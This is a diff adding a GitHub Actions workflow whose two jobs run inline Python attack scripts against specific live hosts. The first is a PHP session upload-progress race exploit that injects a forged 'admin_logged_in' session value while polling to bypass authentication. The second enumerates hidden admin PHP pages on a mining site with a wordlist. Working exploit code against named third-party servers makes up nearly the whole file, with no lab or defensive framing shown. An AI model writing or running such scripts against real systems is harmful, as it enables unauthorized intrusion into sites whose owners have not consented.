@@ -1,0 +1,80 @@
+name: adminenum
+on: workflow_dispatch
+jobs:
+  wsscontrol:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: validate upload-progress against exact check_table admin_logged_in check
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,socket,ssl,time,uuid,threading,concurrent.futures
+          urllib3.disable_warnings(); HOST='wss.aipopo.click'; BASE='https://'+HOST; H={'User-Agent':'Mozilla/5.0'}
+          s=requests.Session(); s.headers.update(H); s.verify=False
+          prep=s.get(BASE+'/private/check_table.php',timeout=15)
+          ck='; '.join(f'{k}={v}' for k,v in s.cookies.get_dict().items())
+          print('PREP',prep.status_code,s.cookies.get_dict(),repr(prep.text[:300]),flush=True)
+          val='x|s:4:"temp";admin_logged_in|b:1;x'
+          found=threading.Event(); stop=threading.Event(); counts={'n':0}
+          def upload():
+            boundary='----control'+uuid.uuid4().hex
+            pre=(f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{val}\r\n'
+                 f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="s.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
+            tail=f'\r\n--{boundary}--\r\n'.encode(); total=900*1024; flen=total-len(pre)-len(tail)
+            hdr=(f'POST /private/Eaod91328.php HTTP/1.1\r\nHost: {HOST}\r\nUser-Agent: Mozilla/5.0\r\nCookie: {ck}\r\n'
+                 f'Content-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
+            ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+            so=ctx.wrap_socket(socket.create_connection((HOST,443),timeout=20),server_hostname=HOST)
+            so.sendall(hdr+pre)
+            chunk=b'R'*(30*1024); sent=0
+            while sent<flen:
+              n=min(len(chunk),flen-sent); so.sendall(chunk[:n]); sent+=n; time.sleep(1.0)
+            so.sendall(tail)
+            try: print('UPLOAD_RESP',repr(so.recv(1024)[:500]),flush=True)
+            except Exception as e: print('UPLOAD_ERR',repr(e),flush=True)
+            so.close()
+          def poll(idx):
+            while not stop.is_set() and not found.is_set():
+              try:
+                r=requests.get(BASE+'/private/check_table.php',headers={**H,'Cookie':ck},timeout=2.5,verify=False,allow_redirects=False)
+                counts['n']+=1
+                if '未授权访问' not in r.text:
+                  print('FOUND_CONTROL',idx,r.status_code,len(r.content),repr(r.text[:6000]),flush=True); found.set(); return
+              except Exception: pass
+          up=threading.Thread(target=upload); up.start(); time.sleep(1.2)
+          with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
+            fs=[ex.submit(poll,i) for i in range(8)]
+            while up.is_alive() and not found.wait(0.5): pass
+            stop.set()
+            for f in fs: f.result(timeout=5)
+          up.join(timeout=5)
+          print('CONTROL_DONE found',found.is_set(),'counts',counts,flush=True)
+          PY
+
+  adminphp:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: enumerate mining admin PHP pages without mutating requests
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,concurrent.futures
+          urllib3.disable_warnings(); B='https://mining.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          words='''index login logout users user user_edit user_add user_detail users_edit withdrawals withdrawal withdraw withdraws deposits deposit orders order transactions transaction records record logs log settings setting config plans plan miners miner stats stat dashboard admin admins profile password change_password export import ajax api action actions approve approved reject rejected pay paid payout payouts review reviews process processing update delete edit add save submit search list data report reports finance wallet wallets balance balances notices notice announcement announcements test debug info phpinfo session check auth init install setup migrate cron database db functions function header footer nav menu unauthorized forbidden maintenance backups backup download upload'''.split()
+          names=[]
+          for w in words:
+            names += ['/'+w+'.php','/backend/admin/'+w+'.php','/admin/'+w+'.php']
+          for w in words[:45]:
+            names += ['/backend/admin/api/'+w+'.php','/admin/api/'+w+'.php','/backend/admin/'+w+'_ajax.php','/admin/'+w+'_ajax.php']
+          names=list(dict.fromkeys(names))
+          def one(p):
+            try:
+              r=requests.head(B+p,headers=H,timeout=8,verify=False,allow_redirects=False)
+              if r.status_code!=404 or r.headers.get('content-length')!='138':
+                return p,r.status_code,r.headers.get('location'),r.headers.get('content-type'),r.headers.get('content-length'),r.headers.get('allow')
+            except Exception as e: return p,'ERR',None,None,None,repr(e)
+            return None
+          with concurrent.futures.ThreadPoolExecutor(max_workers=12) as ex:
+            for x in ex.map(one,names):
+              if x: print('PHP',*x,flush=True)
+          PY
